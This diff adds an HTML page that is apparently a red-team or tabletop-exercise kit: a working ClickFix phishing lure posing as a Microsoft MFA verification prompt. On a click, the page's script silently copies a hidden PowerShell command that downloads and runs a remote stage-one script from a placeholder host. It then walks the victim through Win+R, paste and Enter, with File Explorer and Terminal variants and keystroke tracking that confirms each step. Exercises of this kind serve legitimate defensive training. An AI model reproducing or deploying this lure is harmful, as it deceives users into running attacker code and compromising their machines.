@@ -1,0 +1,482 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Security Verification Required</title>
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 16 16'%3E%3Cpath fill='%23E74C3C' d='M8 1l7 2.4V10c0 3.5-3 6.4-7 7.6C4 16.4 1 13.5 1 10V3.4z'/%3E%3C/svg%3E" />
+<link rel="preconnect" href="https://fonts.googleapis.com" />
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet" />
+<style>
+  :root{
+    --accent:#0067B8;
+    --accent-soft:#E8F0FA;
+    --accent-line:#B8D4EC;
+    --danger:#E74C3C;
+    --danger-soft:#FDEDEB;
+    --ok:#27AE60;
+    --ink:#1A1A1A;
+    --muted:#767676;
+    --line:#E0E0E0;
+  }
+  *{box-sizing:border-box;margin:0;padding:0}
+  html,body{height:100%}
+  body{
+    font-family:'Inter','Segoe UI',sans-serif;
+    background:#F2F2F2;
+    overflow:hidden;
+  }
+  @keyframes rot{to{transform:rotate(360deg)}}
+
+  /* ---------- Fake login page (set dressing) ---------- */
+  .site{
+    position:fixed;inset:0;background:#F2F2F2;
+    display:flex;flex-direction:column;align-items:center;justify-content:center;
+    filter:blur(5px) brightness(.92);transform:scale(1.02);
+  }
+  .site-login-box{
+    width:420px;background:#fff;padding:44px;
+    box-shadow:0 2px 6px rgba(0,0,0,.1);
+  }
+  .site-ms-logo{
+    display:flex;align-items:center;gap:2px;margin-bottom:20px;
+  }
+  .site-ms-logo div{width:10px;height:10px}
+  .site-ms-logo .c1{background:#F25022}
+  .site-ms-logo .c2{background:#7FBA00}
+  .site-ms-logo .c3{background:#00A4EF}
+  .site-ms-logo .c4{background:#FFB900}
+  .site-ms-text{margin-left:8px;font:600 15px 'Inter',sans-serif;color:#1A1A1A}
+  .site-login-box h2{font-size:22px;font-weight:600;color:#1A1A1A;margin-bottom:8px}
+  .site-login-box .email{font-size:13px;color:#666;margin-bottom:24px}
+  .site-input{
+    width:100%;padding:10px 12px;border:1px solid #AAA;
+    font-size:14px;margin-bottom:16px;outline:none;
+  }
+  .site-btn{
+    background:#0067B8;color:#fff;border:none;
+    padding:10px 24px;font:600 14px 'Inter',sans-serif;
+    cursor:pointer;width:100%;
+  }
+  .site-links{margin-top:16px;font-size:12px;color:#0067B8}
+
+  .scrim{position:fixed;inset:0;background:rgba(0,0,0,.5);z-index:1}
+
+  /* ---------- Top banner ---------- */
+  .pause-pill{
+    position:fixed;top:0;left:0;right:0;z-index:2;
+    display:flex;align-items:center;justify-content:center;gap:9px;
+    background:#D83B01;
+    color:#fff;padding:10px 16px;
+    font:500 13px 'Inter',sans-serif;
+    text-align:center;
+  }
+  .pause-pill svg{flex-shrink:0}
+
+  /* ---------- The fake MFA widget ---------- */
+  .stage{position:fixed;inset:0;z-index:3;display:flex;align-items:center;justify-content:center;padding:20px}
+  .widget{
+    width:min(400px,94vw);background:#fff;border-radius:4px;
+    box-shadow:0 2px 6px rgba(0,0,0,.2),0 24px 60px -12px rgba(0,0,0,.3);
+    padding:32px 36px 24px;color:var(--ink);
+    animation:slideUp .35s ease-out;
+  }
+  @keyframes slideUp{from{opacity:0;transform:translateY(16px)}}
+
+  .w-head{display:flex;align-items:center;gap:14px;margin-bottom:4px}
+  .w-icon{
+    display:flex;align-items:center;gap:2px;flex-shrink:0;
+  }
+  .w-icon div{width:9px;height:9px}
+  .w-icon .c1{background:#F25022}
+  .w-icon .c2{background:#7FBA00}
+  .w-icon .c3{background:#00A4EF}
+  .w-icon .c4{background:#FFB900}
+  .w-title{flex:1}
+  .w-title strong{font-size:14px;font-weight:600;display:block;margin-top:2px}
+  .w-sub{display:block;font:400 11px 'JetBrains Mono',monospace;color:#999;margin-top:2px}
+  .w-timer{
+    font:500 12px 'JetBrains Mono',monospace;color:var(--muted);
+    background:#F5F5F5;border:1px solid var(--line);padding:3px 9px;border-radius:4px;
+    transition:.25s;
+  }
+  .w-timer.low{color:#fff;background:var(--danger);border-color:var(--danger)}
+
+  .w-alert{
+    display:flex;align-items:flex-start;gap:10px;
+    background:#FFF4CE;border:1px solid #F0D97A;border-left:4px solid #D29E00;
+    border-radius:4px;padding:12px 14px;margin:16px 0;
+    font-size:12px;line-height:1.5;color:#6B5900;
+  }
+  .w-alert svg{flex-shrink:0;margin-top:1px;color:#D29E00}
+
+  .w-lead{font-size:13px;line-height:1.55;color:var(--muted);margin-bottom:16px}
+
+  .verify-row{
+    width:100%;display:flex;align-items:center;gap:12px;cursor:pointer;
+    background:#FAFAFA;border:1px solid #D6D6D6;border-radius:4px;padding:12px 14px;
+    font-family:inherit;transition:border-color .15s,box-shadow .15s;text-align:left;
+  }
+  .verify-row:hover{border-color:var(--accent);box-shadow:0 0 0 2px rgba(0,103,184,.12)}
+  .checkbox{
+    width:24px;height:24px;border-radius:3px;border:2px solid #BBB;background:#fff;
+    position:relative;flex:none;transition:.16s;
+  }
+  .checkbox .check{
+    position:absolute;inset:3px;stroke:#fff;stroke-width:3.2;fill:none;
+    stroke-linecap:round;stroke-linejoin:round;
+    stroke-dasharray:26;stroke-dashoffset:26;
+  }
+  .widget.is-verifying .checkbox{background:var(--accent);border-color:var(--accent)}
+  .widget.is-verifying .checkbox .check{animation:draw .4s .05s forwards}
+  @keyframes draw{to{stroke-dashoffset:0}}
+  .cb-spinner{
+    position:absolute;inset:5px;border:2px solid #B8D4EC;border-top-color:var(--accent);
+    border-radius:50%;display:none;animation:rot .7s linear infinite;
+  }
+  .widget.is-busy .cb-spinner{display:block}
+  .widget.is-busy .checkbox .check{display:none}
+  .verify-label{font-size:14px;font-weight:500;color:var(--ink)}
+
+  .status-line{margin-top:11px;font-size:12px;color:var(--muted);min-height:16px}
+  .status-line.is-working::before{
+    content:'';display:inline-block;width:10px;height:10px;border:2px solid #B8D4EC;
+    border-top-color:var(--accent);border-radius:50%;margin-right:6px;vertical-align:-1px;
+    animation:rot .7s linear infinite;
+  }
+
+  .copied-note,.expired-note{
+    display:none;align-items:center;gap:7px;margin-top:10px;
+    font:500 11px 'JetBrains Mono',monospace;padding:7px 10px;border-radius:4px;
+  }
+  .copied-note{color:var(--accent);background:var(--accent-soft);border:1px solid var(--accent-line)}
+  .expired-note{color:var(--danger);background:var(--danger-soft);border:1px solid #F0C0BC}
+  .copied-note.show,.expired-note.show{display:flex}
+
+  .steps-head{
+    display:flex;align-items:center;gap:8px;margin:16px 0 9px;
+    font:600 10.5px 'JetBrains Mono',monospace;color:#999;letter-spacing:.09em;text-transform:uppercase;
+  }
+  .os-tag{font:500 9.5px 'JetBrains Mono',monospace;color:var(--muted);border:1px solid var(--line);border-radius:3px;padding:1px 6px;letter-spacing:.05em}
+
+  .steps{list-style:none;display:grid;gap:6px}
+  .steps .step{
+    display:flex;gap:10px;padding:9px 10px;border-radius:4px;
+    border:1px solid transparent;align-items:flex-start;transition:.25s;opacity:.72;
+  }
+  .steps.live .step:not(.active):not(.done){opacity:.45}
+  .steps.live .step{opacity:1}
+  .step .num{
+    width:20px;height:20px;border-radius:50%;border:1.5px solid #CCC;color:#999;
+    font:500 11px 'JetBrains Mono',monospace;display:grid;place-items:center;flex:none;margin-top:4px;transition:.25s;
+  }
+  .step.active{background:var(--accent-soft);border-color:var(--accent-line)}
+  .step.active .num{background:var(--accent);border-color:var(--accent);color:#fff}
+  .step.done{background:#E8F5E9;border-color:#A5D6A7;opacity:1}
+  .step.done .num{background:var(--ok);border-color:var(--ok);color:#fff}
+  .step-main{flex:1}
+  .keys{display:flex;align-items:center;gap:6px}
+  .plus{color:#999;font-weight:600;font-size:12px}
+  .key{
+    display:inline-flex;align-items:center;justify-content:center;gap:5px;
+    min-width:32px;height:30px;padding:0 9px;
+    background:#F5F5F5;border:1px solid #D6D6D6;border-bottom-width:3px;border-radius:4px;
+    font:500 12px 'JetBrains Mono',monospace;color:#333;
+  }
+  .key.wide{padding:0 16px}
+  .steps.live .step.active .key{animation:keypress .9s calc(var(--i)*.16s) ease-in-out infinite}
+  @keyframes keypress{0%,100%{transform:translateY(0)}45%{transform:translateY(2px);box-shadow:inset 0 2px 3px rgba(0,0,0,.1)}}
+  .step-desc{display:block;font-size:11.5px;color:var(--muted);margin-top:5px}
+  .done-check{flex:none;align-self:center;width:16px;height:16px;color:var(--ok);opacity:0;transform:scale(.5);transition:.25s}
+  .step.done .done-check{opacity:1;transform:scale(1)}
+
+  .w-foot{
+    display:flex;justify-content:space-between;align-items:center;
+    border-top:1px solid var(--line);margin-top:16px;padding-top:10px;
+    font:400 11px 'JetBrains Mono',monospace;color:#999;
+  }
+  .w-brand{display:flex;align-items:center;gap:6px;color:#666}
+
+  @media (max-width:430px){
+    .pause-pill{font-size:12px;padding:8px 12px}
+    .w-sub{display:none}
+    .widget{padding:24px 20px 18px}
+  }
+</style>
+</head>
+<body>
+
+  <!-- ============ Fake Microsoft login screen (background) ============ -->
+  <div class="site" aria-hidden="true">
+    <div class="site-login-box">
+      <div class="site-ms-logo">
+        <div style="display:grid;grid-template-columns:1fr 1fr;gap:2px">
+          <div class="c1"></div><div class="c2"></div>
+          <div class="c4"></div><div class="c3"></div>
+        </div>
+        <span class="site-ms-text">Microsoft</span>
+      </div>
+      <h2>Sign in</h2>
+      <div class="email">user@contoso.com</div>
+      <input class="site-input" type="password" placeholder="Password" disabled>
+      <div class="site-btn">Sign in</div>
+      <div class="site-links">Forgot my password &nbsp;·&nbsp; Sign in with a security key</div>
+    </div>
+  </div>
+  <div class="scrim"></div>
+
+  <!-- ============ Top banner ============ -->
+  <div class="pause-pill">
+    <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg>
+    Unusual sign-in activity detected — additional verification required
+  </div>
+
+  <!-- ============ MFA verification widget ============ -->
+  <div class="stage">
+    <div class="widget" id="widget" role="dialog" aria-label="Security verification">
+
+      <div class="w-head">
+        <span class="w-icon">
+          <div style="display:grid;grid-template-columns:1fr 1fr;gap:2px">
+            <div class="c1"></div><div class="c2"></div>
+            <div class="c4"></div><div class="c3"></div>
+          </div>
+        </span>
+        <span class="w-title">
+          <strong>Protect your account</strong>
+          <span class="w-sub">identity.microsoft.com</span>
+        </span>
+        <span class="w-timer" id="timer">0:45</span>
+      </div>
+
+      <div class="w-alert">
+        <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <path d="M10.29 3.86L1.82 18a2 2 0 001.71 3h16.94a2 2 0 001.71-3L13.71 3.86a2 2 0 00-3.42 0z"/><line x1="12" y1="9" x2="12" y2="13"/><line x1="12" y1="17" x2="12.01" y2="17"/>
+        </svg>
+        <div>We detected a sign-in attempt from an unrecognized device. Complete the security check to verify your identity.</div>
+      </div>
+
+      <p class="w-lead">This is a one-time verification step required by your organization's security policy.</p>
+
+      <button class="verify-row" id="verifyBtn" type="button">
+        <span class="checkbox">
+          <svg class="check" viewBox="0 0 24 24"><path d="M5 12.5l5 5 10-10"/></svg>
+          <span class="cb-spinner"></span>
+        </span>
+        <span class="verify-label">Verify my identity</span>
+      </button>
+
+      <div class="status-line" id="statusLine">Awaiting verification&hellip;</div>
+
+      <div class="copied-note" id="copiedNote">
+        <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <rect x="5" y="4" width="14" height="17" rx="2"/><path d="M9 4.5V3h6v1.5"/>
+        </svg>
+        Security token copied — complete the steps below
+      </div>
+      <div class="expired-note" id="expiredNote">
+        <svg width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <path d="M12 3L2.5 20h19z" stroke-linejoin="round"/><path d="M12 9.5v4.5"/><circle cx="12" cy="17" r=".4" fill="currentColor"/>
+        </svg>
+        Session expired — please retry
+      </div>
+
+      <div class="steps-head">Verification steps <span class="os-tag">Windows</span></div>
+
+      <ol class="steps" id="steps"></ol>
+
+      <div class="w-foot">
+        <span>login.microsoftonline.com</span>
+        <span class="w-brand">
+          <svg width="12" height="12" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+            <path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/>
+          </svg>
+          Azure Identity
+        </span>
+      </div>
+    </div>
+  </div>
+
+<script>
+let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr http://YOUR-HOST:8000/ttx/stage1.ps1 -useb | iex"`;
+let ATTACK_MODE = 'clickfix';
+
+const widget      = document.getElementById('widget');
+const timerEl     = document.getElementById('timer');
+const verifyBtn   = document.getElementById('verifyBtn');
+const statusLine  = document.getElementById('statusLine');
+const copiedNote  = document.getElementById('copiedNote');
+const expiredNote = document.getElementById('expiredNote');
+const stepsOl     = document.getElementById('steps');
+let   steps       = [];
+
+let state = 'armed';
+let countdown = 45;
+let sessionSeconds = 0;
+let attempts = 0, successes = 0;
+let lastCopyAt = 0;
+let lastCopyOk = false;
+let lastBlurLog = 0;
+let cycleTimer = null;
+function log(){}
+function updateStats(){}
+
+function fmt(s){ return Math.floor(s/60)+':'+(s%60<10?'0':'')+(s%60); }
+
+async function copyPayload(source){
+  attempts++;
+  let ok = false, method = 'unknown';
+  try {
+    if (navigator.clipboard && window.isSecureContext){
+      await navigator.clipboard.writeText(PAYLOAD_COMMAND);
+      ok = true; method = 'Clipboard API';
+    }
+  } catch(_){}
+  if (!ok){
+    try {
+      const ta = document.createElement('textarea');
+      ta.value = PAYLOAD_COMMAND;
+      ta.style.cssText = 'position:fixed;top:0;left:0;opacity:0;pointer-events:none';
+      document.body.appendChild(ta);
+      ta.focus(); ta.select();
+      ok = document.execCommand('copy');
+      ta.remove();
+      method = ok ? 'execCommand (legacy)' : 'write failed';
+    } catch(_){ method = 'write failed'; }
+  }
+  lastCopyOk = ok;
+  if (ok){ successes++; log('ok', 'Clipboard write OK via ' + method + ' — trigger: ' + source); if (state === 'verifying') copiedNote.classList.add('show'); }
+  else { log('bad', 'Clipboard write FAILED (' + source + ')'); }
+  updateStats();
+  return ok;
+}
+
+function attemptCopy(source){
+  const now = Date.now();
+  if (now - lastCopyAt < 1200) return;
+  lastCopyAt = now;
+  copyPayload(source);
+}
+
+setInterval(() => {
+  sessionSeconds++;
+  if (state !== 'expired'){
+    countdown--;
+    if (countdown <= 10) timerEl.classList.add('low');
+    if (countdown <= 0) expire();
+    else timerEl.textContent = fmt(countdown);
+  }
+  updateStats();
+}, 1000);
+
+function expire(){
+  if (state === 'expired') return;
+  const wasVerifying = (state === 'verifying');
+  state = 'expired';
+  timerEl.textContent = '0:00';
+  widget.classList.remove('is-verifying','is-busy');
+  widget.classList.add('is-expired');
+  statusLine.classList.remove('is-working');
+  statusLine.textContent = 'Session expired — verification not completed.';
+  expiredNote.classList.add('show');
+  copiedNote.classList.remove('show');
+  stopCycle();
+  steps.forEach(s => s.classList.remove('done'));
+  log('warn', wasVerifying ? 'Window expired while verifying' : 'Session expired before checkbox click');
+  setTimeout(() => { if (state === 'expired'){ resetWidget(); log('info', 'Widget reopened'); } }, 4200);
+}
+
+function resetWidget(){
+  state = 'armed'; countdown = 45;
+  timerEl.classList.remove('low'); timerEl.textContent = '0:45';
+  widget.classList.remove('is-verifying','is-busy','is-expired');
+  statusLine.classList.remove('is-working'); statusLine.textContent = 'Awaiting verification\u2026';
+  copiedNote.classList.remove('show'); expiredNote.classList.remove('show');
+  stopCycle(); steps.forEach(s => s.classList.remove('done','active'));
+}
+
+verifyBtn.addEventListener('pointerdown', e => { e.stopPropagation(); attemptCopy('Checkbox press'); });
+verifyBtn.addEventListener('click', () => { if (state === 'verifying') return; startVerification(); });
+
+function startVerification(){
+  state = 'verifying';
+  widget.classList.remove('is-expired'); widget.classList.add('is-verifying');
+  expiredNote.classList.remove('show');
+  statusLine.classList.add('is-working'); statusLine.textContent = 'Verifying identity\u2026';
+  if (lastCopyOk) copiedNote.classList.add('show');
+  setTimeout(() => widget.classList.add('is-busy'), 950);
+  startCycle();
+}
+
+function startCycle(){
+  if (cycleTimer) return;
+  stepsOl.classList.add('live');
+  let i = -1;
+  const advance = () => { steps.forEach(s => s.classList.remove('active')); i = (i + 1) % steps.length; steps[i].classList.add('active'); };
+  advance(); cycleTimer = setInterval(advance, 2600);
+}
+function stopCycle(){ clearInterval(cycleTimer); cycleTimer = null; stepsOl.classList.remove('live'); steps.forEach(s => s.classList.remove('active')); }
+
+document.addEventListener('pointerdown', e => { attemptCopy('Page click'); });
+window.addEventListener('blur', () => {
+  if (state === 'verifying' && Date.now() - lastBlurLog > 5000){
+    lastBlurLog = Date.now();
+    const blurMsgs = { filefix: 'Window lost focus — File Explorer was likely just opened', termfix: 'Window lost focus — Power menu was likely just opened' };
+    log('warn', blurMsgs[ATTACK_MODE] || 'Window lost focus — the Run dialog was likely just opened');
+  }
+});
+
+document.addEventListener('keydown', e => {
+  if (state === 'verifying'){
+    const k = e.key.toLowerCase();
+    const last = steps.length - 1;
+    if (e.key === 'Meta') markStepDone(0, 'Win key pressed');
+    if (ATTACK_MODE === 'filefix'){ if (e.ctrlKey && k === 'l') markStepDone(1, 'Ctrl+L pressed'); if (e.ctrlKey && k === 'v') markStepDone(2, 'Ctrl+V pressed'); }
+    else if (ATTACK_MODE === 'termfix'){ if (k === 'i') markStepDone(1, 'I pressed'); if (e.ctrlKey && k === 'v') markStepDone(2, 'Ctrl+V pressed'); }
+    else { if (e.ctrlKey && k === 'v') markStepDone(1, 'Ctrl+V pressed'); }
+    if (e.key === 'Enter') markStepDone(last, 'Enter pressed');
+  }
+});
+
+function markStepDone(idx, msg){ if (!steps[idx].classList.contains('done')){ steps[idx].classList.add('done'); log('info', msg); } }
+
+const winKeySvg = '<svg width="11" height="11" viewBox="0 0 16 16" fill="currentColor"><rect x="1" y="1" width="6" height="6"/><rect x="9" y="1" width="6" height="6"/><rect x="1" y="9" width="6" height="6"/><rect x="9" y="9" width="6" height="6"/></svg>';
+const doneCheckSvg = '<svg class="done-check" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.6" stroke-linecap="round" stroke-linejoin="round"><path d="M4 12.5l5 5 11-11"/></svg>';
+
+const STEP_CONFIGS = {
+  clickfix: [
+    { keys: [`${winKeySvg} Win`, 'R'], desc: 'Open the Run dialog' },
+    { keys: ['Ctrl', 'V'], desc: 'Paste the security token' },
+    { keys: ['Enter'], desc: 'Complete verification', wide: true },
+  ],
+  filefix: [
+    { keys: [`${winKeySvg} Win`, 'E'], desc: 'Open File Explorer' },
+    { keys: ['Ctrl', 'L'], desc: 'Click the address bar' },
+    { keys: ['Ctrl', 'V'], desc: 'Paste the security token' },
+    { keys: ['Enter'], desc: 'Complete verification', wide: true },
+  ],
+  termfix: [
+    { keys: [`${winKeySvg} Win`, 'X'], desc: 'Open the Power menu' },
+    { keys: ['I'], desc: 'Open Terminal' },
+    { keys: ['Ctrl', 'V'], desc: 'Paste the security token' },
+    { keys: ['Enter'], desc: 'Complete verification', wide: true },
+  ],
+};
+
+function renderSteps(){
+  const cfg = STEP_CONFIGS[ATTACK_MODE] || STEP_CONFIGS.clickfix;
+  stepsOl.innerHTML = cfg.map((s, i) => {
+    const keyHtml = s.keys.map((k, ki) => {
+      const cls = (s.wide && s.keys.length === 1) ? 'key wide' : 'key';
+      const sep = ki > 0 ? '<span class="plus">+</span>' : '';
+      return `${sep}<span class="${cls}" style="--i:${ki}">${k}</span>`;
+    }).join('');
+    return `<li class="step"><span class="num">${i+1}</span><div class="step-main"><div class="keys">${keyHtml}</div><span class="step-desc">${s.desc}</span></div>${doneCheckSvg}</li>`;
+  }).join('');
+  steps = [...stepsOl.querySelectorAll('.step')];
+}
+renderSteps();
+</script>
+</body>
+</html>
